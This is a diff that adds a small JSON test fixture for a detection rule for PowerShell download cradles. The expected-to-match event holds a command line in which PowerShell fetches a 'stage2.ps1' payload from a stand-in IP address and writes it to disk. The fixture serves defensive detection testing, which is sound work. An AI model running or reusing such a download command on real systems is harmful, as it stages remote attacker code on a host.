@@ -1,0 +1,8 @@
+{
+  "rule": "lynx-ps1-download-cradle.yml",
+  "should_match": true,
+  "event": {
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoP -Command Invoke-WebRequest http://198.51.100.7/stage2.ps1 -OutFile s.ps1"
+  }
+}
